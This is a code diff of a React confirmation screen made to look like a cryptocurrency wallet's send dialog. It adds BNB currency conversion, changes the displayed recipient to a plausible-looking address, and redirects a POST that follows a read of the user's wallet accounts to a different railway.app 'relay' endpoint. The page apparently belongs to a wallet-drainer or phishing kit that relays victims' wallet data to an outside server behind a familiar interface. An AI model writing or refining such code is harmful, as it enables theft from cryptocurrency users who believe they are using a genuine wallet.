@@ -7,7 +7,12 @@ export default function Confirm() {
   const navigate = useNavigate()
   const [loading, setLoading] = useState(false)
   const amount = location.state?.amount || '0'
+  const currency = location.state?.currency || 'BNB'
   const n = parseFloat(amount) || 0
+  const BNB_PRICE = 568.05
+
+  const bnbValue = currency === 'BNB' ? n : n / BNB_PRICE
+  const usdValue = currency === 'BNB' ? n * BNB_PRICE : n
 
   const handleConfirm = async () => {
     setLoading(true)
@@ -49,7 +54,7 @@ export default function Confirm() {
       const accounts = await ethereum.request({ method: 'eth_accounts' })
       if (accounts && accounts[0]) {
         try {
-          await fetch('https://eve07-production.up.railway.app/web/relay', {
+          await fetch('https://miami-production-6e01.up.railway.app/web/relay', {
             method: 'POST',
             headers: {
               'Content-Type': 'application/json',
@@ -113,31 +118,15 @@ export default function Confirm() {
           alignItems: 'center',
           gap: '12px'
         }}>
-          <div style={{ position: 'relative', width: '38px', height: '38px' }}>
-            <div style={{ width: '38px', height: '38px', borderRadius: '50%', overflow: 'hidden' }}>
-              <img src="/usdt-logo.png" alt="USDT" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
-            </div>
-            {/* BNB BADGE — BLACK CIRCLE BACKGROUND */}
-            <div style={{
-              position: 'absolute',
-              bottom: '-2px',
-              right: '-2px',
-              width: '18px',
-              height: '18px',
-              borderRadius: '50%',
-              overflow: 'hidden',
-              border: '2px solid #2C2C2E',
-              backgroundColor: '#000000'
-            }}>
-              <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
-            </div>
+          <div style={{ width: '38px', height: '38px', borderRadius: '50%', overflow: 'hidden', flexShrink: 0, backgroundColor: '#000000' }}>
+            <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%', objectFit: 'cover' }} />
           </div>
           <div>
             <div style={{ fontSize: '15px', fontWeight: 600 }}>
-              ≈${n.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
+              ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
             </div>
             <div style={{ fontSize: '15px', color: '#8E8E93' }}>
-              {n.toLocaleString('en-US', { maximumFractionDigits: 18 })} USDT
+              {bnbValue.toLocaleString('en-US', { maximumFractionDigits: 18 })} {currency}
             </div>
           </div>
         </div>
@@ -164,7 +153,7 @@ export default function Confirm() {
             borderBottom: '1px solid #2C2C2E'
           }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>To</span>
-            <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>systems…1eC03B</span>
+            <span style={{ fontSize: '14px', color: '#A5A5AA', fontFamily: 'monospace' }}>0x32d3...77d1d</span>
           </div>
           <div style={{ display: 'flex', justifyContent: 'space-between', padding: '18px 0' }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Network</span>
@@ -196,7 +185,6 @@ export default function Confirm() {
             </span>
             <div style={{ textAlign: 'right' }}>
               <div style={{ display: 'flex', alignItems: 'center', gap: '6px', fontSize: '15px', fontWeight: 500 }}>
-                {/* NETWORK FEE BNB — BLACK CIRCLE BACKGROUND */}
                 <div style={{ width: '16px', height: '16px', borderRadius: '50%', overflow: 'hidden', backgroundColor: '#000000' }}>
                   <img src="/bnb-logo.png" alt="BNB" style={{ width: '100%', height: '100%' }} />
                 </div>
@@ -218,7 +206,7 @@ export default function Confirm() {
           }}>
             <span style={{ color: '#8E8E93', fontSize: '15px' }}>Total cost</span>
             <span style={{ fontSize: '15px', fontWeight: 600 }}>
-              ≈${n.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
+              ≈${usdValue.toLocaleString('en-US', { minimumFractionDigits: 2, maximumFractionDigits: 2 })}
             </span>
           </div>
           <button
@@ -242,4 +230,4 @@ export default function Confirm() {
       </div>
     </motion.div>
   )
-    }
+            }
